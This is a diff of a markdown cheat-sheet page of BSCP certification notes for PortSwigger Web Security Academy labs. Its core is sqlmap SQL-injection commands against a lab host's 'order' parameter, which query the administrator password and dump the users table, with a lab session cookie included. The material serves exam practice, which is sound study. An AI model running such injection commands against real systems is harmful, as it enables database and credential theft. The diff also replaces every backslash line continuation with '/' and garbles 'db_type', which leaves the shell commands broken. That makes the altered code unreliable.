@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   BSCP Certification Practical Guide notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: shield
@@ -26,8 +26,8 @@ layout:
 ### BSCP Certification - Cheat Sheet
 
 {% hint style="danger" %}
-**BSCP (Burp Suite Certified Practitioner)** is a **PortSwigger** certification that validates advanced skills in **invasive web applications**. \
-It assesses the ability to identify and exploit real vulnerabilities using **Burp Suite** in a practical environment. \
+**BSCP (Burp Suite Certified Practitioner)** is a **PortSwigger** certification that validates advanced skills in **invasive web applications**. /
+It assesses the ability to identify and exploit real vulnerabilities using **Burp Suite** in a practical environment. /
 This certification is recognized in the field of **cybersecurity** as proof of technical expertise in offensive security.
 {% endhint %}
 
@@ -76,16 +76,16 @@ This certification is recognized in the field of **cybersecurity** as proof of t
 
 <summary>Payload scan</summary>
 
-<pre class="language-bash" data-overflow="wrap"><code class="lang-bash"><strong>sqlmap -u "https://&#x3C;TARGET_HOST>/filtered_search?find=&#x26;organize=5&#x26;order=ASC&#x26;BlogArtist=" \
-</strong>  -p order \
-  --level=5 \
-  --risk=3 \
-  --batch \
-  --threads=10 \
+<pre class="language-bash" data-overflow="wrap"><code class="lang-bash"><strong>sqlmap -u "https://&#x3C;TARGET_HOST>/filtered_search?find=&#x26;organize=5&#x26;order=ASC&#x26;BlogArtist=" /
+</strong>  -p order /
+  --level=5 /
+  --risk=3 /
+  --batch /
+  --threads=10 /
   --cookie="session=&#x3C;SESSION_COOKIE_VALUE>; _lab=&#x3C;LAB_COOKIE_VALUE>"
 </code></pre>
 
-* -DBMS=db\_type --force-DBMS
+* -DBMS=db/_type --force-DBMS
 
 </details>
 
@@ -95,21 +95,21 @@ This certification is recognized in the field of **cybersecurity** as proof of t
 
 {% code overflow="wrap" %}
 ```bash
-sqlmap -u "https://0a1400b40315d2b281a58fd100800004.web-security-academy.net/filtered_search?find=&organize=5&order=ASC&BlogArtist=" \
-  -p order \
-  --level=5 \
-  --risk=3 \
-  --batch \
-  --threads=10 \
-  --sql-query="SELECT password FROM users WHERE username='administrator'" \
+sqlmap -u "https://0a1400b40315d2b281a58fd100800004.web-security-academy.net/filtered_search?find=&organize=5&order=ASC&BlogArtist=" /
+  -p order /
+  --level=5 /
+  --risk=3 /
+  --batch /
+  --threads=10 /
+  --sql-query="SELECT password FROM users WHERE username='administrator'" /
   --dbms=PostgreSQL --force-dbms
   --cookie="session=wQNQm4WZ02ejWneR9Pk9jLFj0CyhL6ZK; _lab=46%7cMCwCFFlBvtBGUO72q7EOE9BRElfWPqyZAhQU6FcgzznQodiX5Tl8CsBk3Z%2bI9k1Wq1bc8fahR4IhUOCdfA1mZQupxKDL9hIHaaFhDD0pHN7AryzO0yL91mmU7MQwQB36UQhzJXMmld2gz%2byaV%2fPoyNwaSVS5yLQREbtaTXV15Kv05MM%3d"
 ```
 {% endcode %}
 
-\--columns -T users -D public
+/--columns -T users -D public
 
-\--dump -T users -C username,password
+/--dump -T users -C username,password
 
 </details>
 
